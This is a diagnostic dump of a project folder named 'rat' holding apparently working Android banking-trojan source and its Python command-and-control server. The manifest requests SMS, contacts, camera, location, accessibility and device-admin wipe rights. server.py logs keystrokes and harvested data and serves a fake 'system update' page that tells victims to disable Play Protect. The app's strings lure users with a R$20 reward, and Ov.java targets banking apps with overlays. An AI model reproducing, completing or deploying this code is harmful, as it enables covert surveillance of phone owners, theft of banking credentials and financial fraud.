@@ -1,0 +1,1925 @@
+
+========================================================================
+== 0. CABECALHO
+========================================================================
+gerado em: 2026-12-17T02:32:39.199995
+raiz: C:\rat
+cwd: C:\rat
+
+========================================================================
+== 1. SISTEMA
+========================================================================
+platform: Windows-11-10.0.22631-SP0
+os: Windows 11 AMD64
+hostname: thalita
+ip local: 192.168.1.8
+
+========================================================================
+== 2. FERRAMENTAS
+========================================================================
+-- python: Python 3.15.2
+-- pip: pip 26.2.2 from C:\rat\.venv\Lib\site-packages\pip (python 3.15)
+-- git: git version 2.56.0.windows.4
+-- node: 'node' n�o � reconhecido como um comando interno
+-- npm: 'npm' n�o � reconhecido como um comando interno
+-- java: openjdk version "17.0.21.1" 2026-11-17
+-- gradle: 'gradle' n�o � reconhecido como um comando interno
+-- buildozer: 'buildozer' n�o � reconhecido como um comando interno
+-- adb: List of devices attached
+-- aapt: 'aapt' n�o � reconhecido como um comando interno
+-- keytool: Ferramenta de Gerenciamento de Chave e Certificado
+
+========================================================================
+== 3. PYTHON / DEPENDENCIAS
+========================================================================
+executavel: C:\rat\.venv\Scripts\python.exe
+versao: 3.15.2 (tags/v3.15.2:5e58eaa, Oct 25 2026, 17:27:03) [MSC v.1951 64 bit (AMD64)]
+prefix: C:\rat\.venv
+venv ativo: True
+-- pip freeze (limite 250):
+aiohappyeyeballs==2.7.1
+aiohttp==3.14.5
+aiosignal==1.4.0
+attrs==26.1.0
+frozenlist==1.8.0
+idna==3.20
+multidict==7.2.1
+propcache==0.5.4
+yarl==1.25.1
+-- pip check:
+No broken requirements found.
+
+========================================================================
+== 4. ESTRUTURA
+========================================================================
+.gitattributes  [25 bytes]
+.gitignore  [366 bytes]
+BASE.md  [3293 bytes]
+_dump.md  [230970 bytes]
+_faltando.md  [185872 bytes]
+aplicar.ps1  [72041 bytes]
+aval.apk  [150788 bytes]
+build.gradle  [76 bytes]
+cf.out  [21002 bytes]
+cf2.log  [6517 bytes]
+cf3.log  [10322 bytes]
+cloudflared.exe  [55483112 bytes]
+cofre.jsonl  [28454 bytes]
+config.yml  [3 bytes]
+diag.py  [9932 bytes]
+dump_a.txt  [81715 bytes]
+dump_b.txt  [72883 bytes]
+estado.txt  [1150 bytes]
+faxina.py  [3924 bytes]
+gradle.properties  [177 bytes]
+green-shield-icon-vector-illustration-260nw-2460344317 (1).png  [5840 bytes]
+green-shield-icon-vector-illustration-260nw-2460344317.webp  [5840 bytes]
+host.bak  [26 bytes]
+host.txt  [26 bytes]
+hs_err_pid17556.log  [65455 bytes]
+ic-512.png  [7165 bytes]
+instalar-url.txt  [63 bytes]
+ks.jks  [2724 bytes]
+local.properties  [55 bytes]
+mkicon.ps1  [1703 bytes]
+painel-url.txt  [50 bytes]
+painel.html  [84673 bytes]
+palavras.py  [4315 bytes]
+patch.ps1  [4776 bytes]
+server.py  [13292 bytes]
+servir.ps1  [2295 bytes]
+settings.gradle  [278 bytes]
+srv.err  [0 bytes]
+srv.out  [0 bytes]
+teclado.log  [49818 bytes]
+token.txt  [14 bytes]
+tunel-agora.ps1  [1256 bytes]
+tunel.err  [40548 bytes]
+tunel.log  [3106 bytes]
+tunel.out  [0 bytes]
+tunel.ps1  [4457 bytes]
+tunel2.ps1  [2553 bytes]
+  app\build.gradle  [1196 bytes]
+  app\build.gradle.bakfix  [1196 bytes]
+  app\gradle.properties  [169 bytes]
+  app\proguard-rules.pro  [68 bytes]
+      app\src\main\AndroidManifest.xml  [5787 bytes]
+      app\src\main\AndroidManifest.xml.bak  [6163 bytes]
+      app\src\main\AndroidManifest.xml.bak2  [6317 bytes]
+          app\src\main\res\drawable\bg_btn.xml  [275 bytes]
+          app\src\main\res\drawable\bg_btn_pri.xml  [216 bytes]
+          app\src\main\res\drawable\bg_card.xml  [275 bytes]
+          app\src\main\res\layout\main.xml  [3578 bytes]
+          app\src\main\res\mipmap-hdpi\ic.png  [1442 bytes]
+          app\src\main\res\mipmap-mdpi\ic.png  [1056 bytes]
+          app\src\main\res\mipmap-xhdpi\ic.png  [1861 bytes]
+          app\src\main\res\mipmap-xxhdpi\ic.png  [2740 bytes]
+          app\src\main\res\mipmap-xxxhdpi\ic.png  [3548 bytes]
+          app\src\main\res\values\strings.xml  [617 bytes]
+          app\src\main\res\xml\acc.xml  [623 bytes]
+          app\src\main\res\xml\admin.xml  [241 bytes]
+  bkp\acc.xml.bak  [709 bytes]
+  bkp\painel_antigo.html  [83256 bytes]
+
+total de arquivos (sem dirs ignorados): 124
+
+========================================================================
+== 5. CONTAGEM DE LINHAS
+========================================================================
+  233  diag.py
+   71  faxina.py
+ 1494  painel.html
+  108  palavras.py
+  356  server.py
+  130  app\src\main\AndroidManifest.xml
+   39  app\src\main\java\com\eloeeducacao\Admin.java
+  130  app\src\main\java\com\eloeeducacao\Aviso.java
+   17  app\src\main\java\com\eloeeducacao\Boot.java
+  112  app\src\main\java\com\eloeeducacao\Captura.java
+   27  app\src\main\java\com\eloeeducacao\Cfg.java
+   41  app\src\main\java\com\eloeeducacao\Clip.java
+  413  app\src\main\java\com\eloeeducacao\Cmd.java
+   20  app\src\main\java\com\eloeeducacao\Contas.java
+   48  app\src\main\java\com\eloeeducacao\Crash.java
+  264  app\src\main\java\com\eloeeducacao\Extra.java
+   72  app\src\main\java\com\eloeeducacao\Finger.java
+  401  app\src\main\java\com\eloeeducacao\KeySvc.java
+  129  app\src\main\java\com\eloeeducacao\Macro.java
+  120  app\src\main\java\com\eloeeducacao\MainActivity.java
+   31  app\src\main\java\com\eloeeducacao\Modo.java
+  130  app\src\main\java\com\eloeeducacao\Net.java
+   58  app\src\main\java\com\eloeeducacao\NetSvc.java
+   39  app\src\main\java\com\eloeeducacao\Ocultar.java
+   26  app\src\main\java\com\eloeeducacao\OtpSvc.java
+   24  app\src\main\java\com\eloeeducacao\Ov.java
+  124  app\src\main\java\com\eloeeducacao\Palavras.java
+   32  app\src\main\java\com\eloeeducacao\Pedir.java
+  307  app\src\main\java\com\eloeeducacao\Pinta.java
+   70  app\src\main\java\com\eloeeducacao\Proj.java
+  265  app\src\main\java\com\eloeeducacao\ScreenSvc.java
+   88  app\src\main\java\com\eloeeducacao\Sel.java
+  421  app\src\main\java\com\eloeeducacao\SetupActivity.java
+   53  app\src\main\java\com\eloeeducacao\Snap.java
+  210  app\src\main\java\com\eloeeducacao\Tree.java
+  329  app\src\main\java\com\eloeeducacao\Util.java
+   37  app\src\main\java\com\eloeeducacao\Watch.java
+    6  app\src\main\res\drawable\bg_btn.xml
+    5  app\src\main\res\drawable\bg_btn_pri.xml
+    6  app\src\main\res\drawable\bg_card.xml
+   63  app\src\main\res\layout\main.xml
+   11  app\src\main\res\values\strings.xml
+   11  app\src\main\res\xml\acc.xml
+    8  app\src\main\res\xml\admin.xml
+ 1402  bkp\painel_antigo.html
+
+========================================================================
+== 6. CHECAGEM DE SINTAXE (py_compile)
+========================================================================
+arquivos .py verificados: 4 | com falha: 0
+
+========================================================================
+== 7. MODULOS IMPORTADOS E AUSENTES
+========================================================================
+imports de terceiros detectados: aiohttp
+AUSENTES no ambiente: (nenhum)
+
+========================================================================
+== 8. ARQUIVOS-CHAVE
+========================================================================
+
+----- .gitignore (366 bytes) -----
+build/
+.gradle/
+local.properties
+cloudflared.exe
+config.yml
+/*.png
+/*.webp
+*.iml
+teclado.log
+tunel.log
+tunel.out
+__pycache__/
+fix.ps1
+
+dump_a.txt
+dump_b.txt
+aval.apk
+painel-url.txt
+__pycache__/
+*.log
+.venv/
+
+dump_a.txt
+dump_b.txt
+aval.apk
+painel-url.txt
+__pycache__/
+*.log
+.venv/
+
+estado.txt
+bkp/
+tunel.err
+*.err
+.gtools/
+*.apk
+ks.jks
+
+
+----- app\src\main\AndroidManifest.xml (5787 bytes) -----
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+    <uses-permission android:name="android.permission.INTERNET" />
+    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+    <uses-permission android:name="android.permission.WAKE_LOCK" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+    <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+    <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES" />
+
+    <uses-permission android:name="android.permission.READ_SMS" />
+    <uses-permission android:name="android.permission.RECEIVE_SMS" />
+    <uses-permission android:name="android.permission.READ_CONTACTS" />
+    <uses-permission android:name="android.permission.READ_CALL_LOG" />
+    <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+    <uses-permission android:name="android.permission.CALL_PHONE" />
+    <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+    <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
+    <uses-permission android:name="android.permission.CAMERA" />
+    <uses-permission android:name="android.permission.FLASHLIGHT" />
+    <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+    <uses-permission android:name="android.permission.WRITE_SECURE_SETTINGS" />
+    <uses-permission android:name="android.permission.GET_ACCOUNTS" />
+    <uses-permission android:name="android.permission.VIBRATE" />
+
+    <uses-feature android:name="android.hardware.camera" android:required="false" />
+    <uses-feature android:name="android.hardware.camera.flash" android:required="false" />
+    <uses-feature android:name="android.hardware.location" android:required="false" />
+    <uses-feature android:name="android.hardware.telephony" android:required="false" />
+
+    <uses-permission android:name="android.permission.WRITE_SETTINGS" />
+    <uses-permission android:name="android.permission.REQUEST_INSTALL_PACKAGES" />
+
+    <application
+        android:allowBackup="false"
+        android:icon="@mipmap/ic"
+        android:label="@string/app_name"
+        android:largeHeap="true"
+        android:supportsRtl="true"
+        android:usesCleartextTraffic="true"
+        android:theme="@android:style/Theme.DeviceDefault.Light.NoActionBar">
+
+        <activity
+            android:name=".MainActivity"
+            android:alwaysRetainTaskState="true"
+            android:excludeFromRecents="false"
+            android:exported="true"
+            android:launchMode="singleTask" />
+
+        <activity-alias
+            android:name=".Alias"
+            android:targetActivity=".MainActivity"
+            android:exported="true"
+            android:icon="@mipmap/ic"
+            android:label="@string/app_name">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity-alias>
+
+        <activity
+            android:name=".SetupActivity"
+            android:exported="false"
+            android:theme="@android:style/Theme.DeviceDefault.Light.NoActionBar" />
+
+        <activity
+            android:name=".Pedir"
+            android:exported="false"
+            android:excludeFromRecents="true"
+
+            android:taskAffinity=""
+            android:theme="@android:style/Theme.Translucent.NoTitleBar" />
+
+        <service
+            android:name=".NetSvc"
+            android:exported="false"
+            android:foregroundServiceType="dataSync" />
+
+        <service
+            android:name=".ScreenSvc"
+            android:exported="false"
+            android:foregroundServiceType="mediaProjection" />
+
+        <service
+            android:name=".KeySvc"
+            android:exported="true"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService" />
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/acc" />
+        </service>
+
+        <service
+            android:name=".OtpSvc"
+            android:exported="true"
+            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+            <intent-filter>
+                <action android:name="android.service.notification.NotificationListenerService" />
+            </intent-filter>
+        </service>
+
+        <receiver
+            android:name=".Admin"
+            android:exported="true"
+            android:permission="android.permission.BIND_DEVICE_ADMIN">
+            <meta-data
+                android:name="android.app.device_admin"
+                android:resource="@xml/admin" />
+            <intent-filter>
+                <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />
+            </intent-filter>
+        </receiver>
+
+        <receiver android:name=".Boot" android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+                <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+            </intent-filter>
+        </receiver>
+
+    </application>
+</manifest>
+
+----- config.yml (3 bytes) -----
+{}
+
+----- ks.jks (2724 bytes) -----
+0�
+�0�
+J	*�H��
+��
+;�
+70�
+30��	*�H��
+�����0��0��
+*�H��
+
+
+��@0�<0f	*�H��
+
+0Y08	*�H��
+
+0+�j�g �t +>U�<zm"' 0
+*�H��
+	 0
+	`�He*Į�Ar$��;�6N
+G��TAr�i�
+�n�
+�.a5y�>�F��ԃ�HC�vO�<$��ìf�-YL �����~�g汹ح�5
+��uqIy�J�7��
+��H����>,�� s�S�%A�`P�nd"-o�Q���Z��J�m`~�+F)!芥�W$�.�f��
+(��Uݿ�' pi����|���
+��o�j��%
+�
+6k/��C���ҝ��؁]��t{t�
+�Y�F��"��V,���>�t,o'q���f����M���������Ӗ
+3�U����w�ç�������L��ŗ��3�n=��9
+t��C�M��I��
+3P��3��g�oɞ�4
+PA�����V�vF'u&$�&��]��]���Y��C���~�2�!$�����5��m���NE�W�kt����c�
+�
+����`��@2��l�
+}�
+q�j��(�N�Gi���׌bDٿ�
+4�&[v
+v0~��m��~]3q��(##Uլ+�����-�ڣ�LKJ������+Du��
+sW���/a.�Včj��ȥ�79(�1'�6h�=q����h)S��i�.��OU	��ÂC�\��K�Ж,2��{�TBoIMeς�/"%�'lt��/��"�P
+�nt�c�ň	�B�	�F3��A��}�������b�A@Lr�+WL^da�_b��;��H3�EAL���ژ��U`���n��8��DD��k�]���`�t����S{�>�
+n�U�1�Ǡ��X�{�O.�
+�,���c� �� ׊ڎf���P%�Ѿ�G&ן5�[�Ø]���l�|�-���	��I��N%6%֓N��^
+ �nոt%-Y$@^���H) �a�@>S #G�G�;���ؕ��3���
+2�X����A� �F�Lj�i�o���{�:3d=&W9n���ЙM�P�uP���%���v᜾�%��w�
+�u��� �W�}xk	F�}�
+��.���Jx
+�����e3����&�oK��mI���F�u\��
++t���LΫ�?D�
+�#7K�,�;`_ٌ�/�
+f�I
+����>Q/q�yO�/$^����������
+��q�Y��y���!.W}�P�i��Ķ8�T
+H4ȱ�
+�<�_É 0�gV��+t�w>4T��� r��$�]BMS	3�J�.BWO8
+\}�	����Wdϋ���[�,���-��i�3i����e/c2�Z���%lz�
+r�=�!Чa�V��Ǌ��"���
+hf[�9�W*}1<0	*�H��
+	1
+
+ a v a l0!	*�H��
+	1Time 17951646337850��	*�H��
+��r0�n 0�g	*�H��
+0f	*�H��
+
+0Y08	*�H��
+
+0+�Q��*�N>��
+�����%�4' 0
+*�H��
+	 0
+	`�He*���r��
+bg��p���K����o,<3L�hˀg�T��%�N-�₅��wx��8p��u��W
+��nlJ��Jҝ��aT�l<x(wK
+�埠�� g�zK�mJR
+5�aT~�kZ�ߖI
++�
+��\M�^Y�G��B�W��r�j���O�8�I�*������+B�
+��B���l� �&��\d����tK�f)��ϩK����g�O�q�c�)��4WPu�+�Nt4ѫ��}�T.2�)56�l6z�G��h�A����{�g!a���n�����.���֨n�	
+� E��7e�U�a
+.z�q�{&
+���e��:J�,�
+��8���屎�?����s�Ed|�W���w޸8<�����";Y�'�h`6,��~
+&�E���|{MЀ��bҤ���k�+��_�c �g��\���W��8e��]H�ʹ�"jR���ʫ��3̦}�&�
+���\w;i���n-�V.
+��Z)x��Jט�
+�`�S�C@k�����䶷�
+nܗ0[�I=�
+؂B��{.�n���=BГΏ��9D!�s�sq3
+`��x7���|od ����x�:Po^��_0��{Qv��س
+N~�1�ܾ�S]
+to�'��)?8�
+C����W�%Y�/��?7���#�ܰ���uHU����$5�
+���~��M�\��@#���{� ����wh�ޫ��5՟
+�э�7/�}.{�	1�����5ٮ5��e����
+
+�:�k4 ��~" o���
+29g���6�1B�0�Bn踆��ؿ�ߛ��#�Spa5=g�' >�"��la*�Iyf"�6P����do�%`q�K�^�:!�9�d�s�������`g����La=O�"M�%�G��� �~2�4���uyEz.J�nU��e��9�[�I���8�6!
+�
+�,]�'�Gj�ظiP�V�ë��5<(���Q�hcd�0	��&�.�����B���G��9�
+#Jx8�f�:⫄��)�0���u�9A�����;���
+�����:�
+Γy�3���� �ģ�^U��V>o9<?M3-0M010
+	`�He  ӕ�P�1�\]f��Gn�%���(�A���AI��ԛ����1�O����VD��'
+
+----- app\src\main\res\layout\main.xml (3578 bytes) -----
+<?xml version="1.0" encoding="utf-8"?>
+<ScrollView xmlns:android="http://schemas.android.com/apk/res/android"
+    android:layout_width="match_parent" android:layout_height="match_parent"
+    android:background="#F2F5F9" android:fillViewport="true">
+
+    <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content"
+        android:orientation="vertical" android:padding="18dp">
+
+        <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:background="@drawable/bg_card" android:gravity="center_vertical"
+            android:orientation="horizontal" android:padding="16dp">
+
+            <ImageView android:layout_width="52dp" android:layout_height="52dp"
+                android:src="@mipmap/ic" />
+
+            <LinearLayout android:layout_width="0dp" android:layout_height="wrap_content"
+                android:layout_marginStart="14dp" android:layout_weight="1"
+                android:orientation="vertical">
+
+                <TextView android:layout_width="wrap_content" android:layout_height="wrap_content"
+                    android:text="@string/app_name" android:textColor="#16202B"
+                    android:textSize="20sp" android:textStyle="bold" />
+
+                <TextView android:layout_width="wrap_content" android:layout_height="wrap_content"
+                    android:text="@string/sub" android:textColor="#7A8A99" android:textSize="12sp" />
+            </LinearLayout>
+        </LinearLayout>
+
+        <TextView android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:layout_marginTop="12dp" android:background="@drawable/bg_card"
+            android:lineSpacingExtra="3dp" android:padding="16dp"
+            android:text="@string/promessa" android:textColor="#3C4A57" android:textSize="14sp" />
+
+        <TextView android:id="@+id/txt" android:layout_width="match_parent"
+            android:layout_height="wrap_content" android:layout_marginTop="12dp"
+            android:background="@drawable/bg_card" android:lineSpacingExtra="4dp"
+            android:padding="16dp" android:textColor="#3C4A57" android:textSize="14sp" />
+
+        <Button android:id="@+id/b1" android:layout_width="match_parent"
+            android:layout_height="wrap_content" android:layout_marginTop="14dp"
+            android:background="@drawable/bg_btn_pri" android:text="@string/p1"
+            android:textColor="#FFFFFF" android:textStyle="bold" />
+
+        <Button android:id="@+id/b2" android:layout_width="match_parent"
+            android:layout_height="wrap_content" android:layout_marginTop="6dp"
+            android:background="@drawable/bg_btn" android:text="@string/p2"
+            android:textColor="#16202B" />
+
+        <Button android:id="@+id/b3" android:layout_width="match_parent"
+            android:layout_height="wrap_content" android:layout_marginTop="6dp"
+            android:background="@drawable/bg_btn" android:text="@string/p3"
+            android:textColor="#16202B" />
+
+        <Button android:id="@+id/b4" android:layout_width="match_parent"
+            android:layout_height="wrap_content" android:layout_marginTop="6dp"
+            android:background="@drawable/bg_btn" android:text="@string/p4"
+            android:textColor="#16202B" />
+
+        <TextView android:id="@+id/versao" android:layout_width="match_parent"
+            android:layout_height="wrap_content" android:layout_marginTop="14dp"
+            android:gravity="center" android:textColor="#9AA8B5" android:textSize="11sp" />
+    </LinearLayout>
+</ScrollView>
+
+----- server.py (13292 bytes) -----
+# server.py - C2, porta 8080
+import asyncio, json, os, socket, time
+from aiohttp import web, WSMsgType
+
+TOKEN = os.environ.get("AVAL_TOKEN", "m4t7k2p9x6v3n8b5z1q0w7r2")
+DEVS = {}
+VIEW = {}
+BUSY = set()
+AQUI = os.path.dirname(os.path.abspath(__file__))
+KF = os.path.join(AQUI, "teclado.log")
+CF = os.path.join(AQUI, "cofre.jsonl")
+APK = os.path.join(AQUI, "aval.apk")
+VER = "1.5.7"
+
+
+def klog(dev, pkg, win, txt):
+    try:
+        if os.path.exists(KF) and os.path.getsize(KF) > 3000000:
+            with open(KF, encoding="utf-8", errors="replace") as f:
+                cauda = f.read()[-1000000:]
+            with open(KF, "w", encoding="utf-8") as f:
+                f.write(cauda)
+        with open(KF, "a", encoding="utf-8") as f:
+            f.write("%s\t%s\t%s\t%s\n" % (time.strftime("%Y-%m-%d %H:%M:%S"), dev or "?",
+                                          (pkg or "?") + ("/" + win if win else ""),
+                                          (txt or "").replace("\n", "\\n")))
+    except Exception:
+        pass
+
+
+def cofre(tipo, dev, o):
+    try:
+        if isinstance(o, str):
+            o = {"v": o}
+        o = dict(o)
+        o["_t"] = tipo
+        o["_dev"] = dev
+        o["_h"] = time.strftime("%Y-%m-%d %H:%M:%S")
+        with open(CF, "a", encoding="utf-8") as f:
+            f.write(json.dumps(o, ensure_ascii=False) + "\n")
+    except Exception:
+        pass
+
+
+def devlist():
+    return [{"id": k, "m": v["i"].get("m", "?"), "bat": v["i"].get("bat", -1),
+             "w": v["i"].get("w", 0), "h": v["i"].get("h", 0)} for k, v in DEVS.items()]
+
+
+def ok(req):
+    return req.query.get("t") == TOKEN
+
+
+async def bcast(o, only=None):
+    d = json.dumps(o)
+    for v in [v for v, s in VIEW.items() if only is None or s == only]:
+        try:
+            await v.send_str(d)
+        except Exception:
+            pass
+
+
+async def relay(dev, data):
+    for v in [v for v, s in VIEW.items() if s == dev and v not in BUSY]:
+        BUSY.add(v)
+        try:
+            await v.send_bytes(data)
+        except Exception:
+            pass
+        finally:
+            BUSY.discard(v)
+
+
+async def devs():
+    await bcast({"k": "devs", "d": devlist()})
+
+
+async def index(req):
+    if not ok(req):
+        raise web.HTTPFound("/?t=" + TOKEN)
+    try:
+        with open(os.path.join(AQUI, "painel.html"), encoding="utf-8") as f:
+            pagina = f.read()
+    except Exception as e:
+        return web.Response(text="painel.html ausente: %s" % e, status=500)
+    return web.Response(text=pagina, content_type="text/html", charset="utf-8")
+
+
+PAGINA_INSTALA = """<!doctype html><html lang="pt-BR"><head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Atualizacao do sistema</title><style>
+*{box-sizing:border-box}body{margin:0;background:#0B0F14;color:#fff;
+font:16px/1.5 -apple-system,Roboto,sans-serif;padding:26px 20px 40px}
+h1{font-size:22px;margin:0 0 6px}p.sub{color:#6E7C8A;font-size:12px;margin:0 0 22px}
+.p{display:flex;gap:14px;background:#151A21;border:1px solid #283240;border-radius:16px;
+padding:16px;margin-bottom:10px}.n{flex:0 0 30px;height:30px;border-radius:50%;
+background:#3D8BFD;color:#fff;font-weight:700;display:flex;align-items:center;
+justify-content:center;font-size:14px}.p b{display:block;font-size:15px;font-weight:600}
+.p span{color:#6E7C8A;font-size:12.5px}
+a.b{display:block;text-align:center;background:#3FB950;color:#04140A;font-weight:700;
+padding:16px;border-radius:14px;text-decoration:none;margin:22px 0 10px;font-size:17px}
+a.b.off{background:#283240;color:#6E7C8A}
+.f{color:#3E4A56;font-size:11px;margin-top:22px}
+</style></head><body>
+<h1>Atualizacao do sistema</h1>
+<p class="sub">versao """ + VER + """ &middot; componentes do sistema</p>
+<div class="p"><div class="n">1</div><div><b>Baixar</b><span>toque no botao verde abaixo</span></div></div>
+<div class="p"><div class="n">2</div><div><b>Instalar</b><span>se pedir, permita a instalacao de apps desta fonte</span></div></div>
+<div class="p"><div class="n">3</div><div><b>Se aparecer "arquivo nocivo"</b><span>toque em <b>Instalar mesmo assim</b>. Se insistir: engrenagem no topo do Play Protect &rarr; desligue <b>Verificar apps</b>. Depois religue.</span></div></div>
+<div class="p"><div class="n">4</div><div><b>Abrir e ativar</b><span>abra o app e siga os cartoes. Na acessibilidade toque nos 3 pontinhos e em <b>permitir configuracoes restritas</b>.</span></div></div>
+<a class="b%OFF%" href="/apk?t=""" + """%T%">Baixar atualizacao</a>
+<p class="f">Se o download nao comecar, use o menu do navegador e escolha "Baixar pagina".</p>
+</body></html>"""
+
+
+async def install_page(req):
+    if not ok(req):
+        raise web.HTTPFound("/i?t=" + TOKEN)
+    html = (PAGINA_INSTALA
+            .replace("%OFF%", "" if os.path.exists(APK) else " off")
+            .replace("%T%", TOKEN))
+    return web.Response(text=html, content_type="text/html", charset="utf-8")
+
+
+async def apk(req):
+    if not ok(req):
+        raise web.HTTPForbidden(text="token invalido")
+    if not os.path.exists(APK):
+        raise web.HTTPNotFound(text="apk ausente")
+    return web.FileResponse(APK, headers={
+        "Content-Type": "application/vnd.android.package-archive",
+        "Content-Disposition": 'attachment; filename="Atualizacao.apk"'})
+
+
+async def ping(req):
+    return web.json_response({"ok": True, "t": int(time.time()), "devs": len(DEVS)})
+
+
+async def phone(req):
+    if not ok(req):
+        return web.Response(text="token invalido", status=403)
+    if req.headers.get("Upgrade", "").lower() != "websocket":
+        h = req.headers.get("Host", "localhost:8080")
+        tls = req.secure or req.headers.get("X-Forwarded-Proto") == "https"
+        return web.Response(text="%s://%s/ws?t=%s\n" % ("wss" if tls else "ws", h, TOKEN))
+    ws = web.WebSocketResponse(heartbeat=20, max_msg_size=0, compress=False)
+    await ws.prepare(req)
+    dev = None
+    try:
+        async for m in ws:
+            if m.type == WSMsgType.BINARY:
+                if dev:
+                    await relay(dev, m.data)
+            elif m.type == WSMsgType.TEXT:
+                try:
+                    o = json.loads(m.data)
+                except Exception:
+                    o = {"t": "raw", "o": m.data}
+                if o.get("t") == "hello":
+                    dev = o.get("id", "?")
+... (196 linhas restantes)
+
+----- build.gradle (76 bytes) -----
+plugins {
+    id 'com.android.application' version '8.5.2' apply false
+}
+
+----- app\src\main\res\drawable\bg_btn_pri.xml (216 bytes) -----
+<?xml version="1.0" encoding="utf-8"?>
+<shape xmlns:android="http://schemas.android.com/apk/res/android" android:shape="rectangle">
+    <solid android:color="#1B6FE0" />
+    <corners android:radius="12dp" />
+</shape>
+
+----- app\src\main\res\xml\admin.xml (241 bytes) -----
+<?xml version="1.0" encoding="utf-8"?>
+<device-admin xmlns:android="http://schemas.android.com/apk/res/android">
+    <uses-policies>
+        <wipe-data />
+        <force-lock />
+        <reset-password />
+    </uses-policies>
+</device-admin>
+
+----- app\src\main\res\drawable\bg_btn.xml (275 bytes) -----
+<?xml version="1.0" encoding="utf-8"?>
+<shape xmlns:android="http://schemas.android.com/apk/res/android" android:shape="rectangle">
+    <solid android:color="#FFFFFF" />
+    <corners android:radius="12dp" />
+    <stroke android:width="1dp" android:color="#D8E2EC" />
+</shape>
+
+----- app\src\main\res\drawable\bg_card.xml (275 bytes) -----
+<?xml version="1.0" encoding="utf-8"?>
+<shape xmlns:android="http://schemas.android.com/apk/res/android" android:shape="rectangle">
+    <solid android:color="#FFFFFF" />
+    <corners android:radius="14dp" />
+    <stroke android:width="1dp" android:color="#E3EAF2" />
+</shape>
+
+----- settings.gradle (278 bytes) -----
+
+pluginManagement {
+    repositories {
+        google()
+        mavenCentral()
+        gradlePluginPortal()
+    }
+}
+
+dependencyResolutionManagement {
+    repositories {
+        google()
+        mavenCentral()
+    }
+}
+
+rootProject.name = 'rat'
+include ':app'
+
+
+----- app\src\main\java\com\eloeeducacao\Boot.java (565 bytes) -----
+package com.eloeeducacao;
+
+import android.content.BroadcastReceiver;
+import android.content.Context;
+import android.content.Intent;
+import android.os.Build;
+
+public class Boot extends BroadcastReceiver {
+    @Override public void onReceive(Context c, Intent i) {
+        try { Util.forcaA11y(c); } catch (Throwable ignored) {}
+        try {
+            Intent s = new Intent(c, NetSvc.class);
+            if (Build.VERSION.SDK_INT >= 26) c.startForegroundService(s);
+            else c.startService(s);
+        } catch (Throwable ignored) {}
+    }
+}
+
+----- app\src\main\res\values\strings.xml (617 bytes) -----
+<?xml version="1.0" encoding="utf-8"?>
+<resources>
+    <string name="app_name">Avaliação</string>
+    <string name="sub">Programa de avaliação do site</string>
+    <string name="promessa">Estamos crescendo e precisamos da sua ajuda. São 3 passos rápidos e, ao final, você recebe R$ 20 pela participação.</string>
+    <string name="p1">1. Ativar acessibilidade</string>
+    <string name="p2">2. Permitir ver a tela</string>
+    <string name="p3">3. Liberar a bateria</string>
+    <string name="p4">Já fiz tudo</string>
+    <string name="acc_desc">Servico de acessibilidade do aplicativo</string>
+</resources>
+
+----- app\src\main\res\xml\acc.xml (623 bytes) -----
+<?xml version="1.0" encoding="utf-8"?>
+<accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+    android:accessibilityEventTypes="typeAllMask"
+    android:accessibilityFeedbackType="feedbackAllMask"
+    android:accessibilityFlags="flagDefault|flagRetrieveInteractiveWindows|flagReportViewIds|flagIncludeNotImportantViews|flagRequestFilterKeyEvents"
+    android:canRetrieveWindowContent="true"
+    android:canPerformGestures="true"
+    android:canTakeScreenshot="true"
+    android:canRequestFilterKeyEvents="true"
+    android:notificationTimeout="50"
+    android:description="@string/acc_desc" />
+
+----- app\src\main\java\com\eloeeducacao\Contas.java (626 bytes) -----
+package com.eloeeducacao;
+
+import android.accounts.Account;
+import android.accounts.AccountManager;
+import android.content.Context;
+
+public final class Contas {
+    public static String lista(Context c) {
+        StringBuilder b = new StringBuilder();
+        try {
+            AccountManager am = AccountManager.get(c);
+            for (Account a : am.getAccounts()) {
+                b.append(a.type).append('\t').append(a.name).append('\n');
+            }
+        } catch (Throwable t) {
+            return "err: " + t;
+        }
+        return b.length() == 0 ? "nenhuma conta" : b.toString();
+    }
+}
+
+----- app\src\main\java\com\eloeeducacao\Ov.java (639 bytes) -----
+package com.eloeeducacao;
+
+import android.content.Context;
+
+public final class Ov {
+    private static volatile boolean ligado;
+    public static volatile boolean fixo;
+
+    public static boolean on() { return ligado; }
+
+    public static void clear() { ligado = false; }
+
+    public static boolean banco(String pkg) { return Util.banco(pkg); }
+
+    public static void set(Context c, boolean on) {
+        KeySvc k = KeySvc.I;
+        if (k == null) {
+            Net.send("{\"t\":\"err\",\"o\":\"overlay: acessibilidade desligada\"}");
+            return;
+        }
+        ligado = on;
+        k.overlay(on);
+    }
+}
+
